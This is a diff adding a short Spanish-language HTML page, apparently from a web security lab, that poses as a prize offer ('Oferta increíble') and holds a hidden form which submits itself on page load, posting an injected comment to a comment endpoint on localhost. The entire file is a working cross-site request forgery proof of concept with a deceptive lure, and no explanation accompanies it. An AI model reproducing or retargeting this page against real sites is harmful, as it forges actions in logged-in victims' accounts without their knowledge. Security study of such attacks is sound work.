@@ -1,0 +1,14 @@
+<!DOCTYPE html>
+<html>
+<head><title>Oferta increíble</title></head>
+<body>
+    <h1>Cargando tu premio...</h1>
+    <!-- Este formulario se autoenvía al cargar la página -->
+    <form id="ataque" action="http://localhost:5001/submit_comment" method="POST">
+        <input type="hidden" name="comment" value="Comentario inyectado por CSRF">
+    </form>
+    <script>
+        document.getElementById('ataque').submit();
+    </script>
+</body>
+</html>
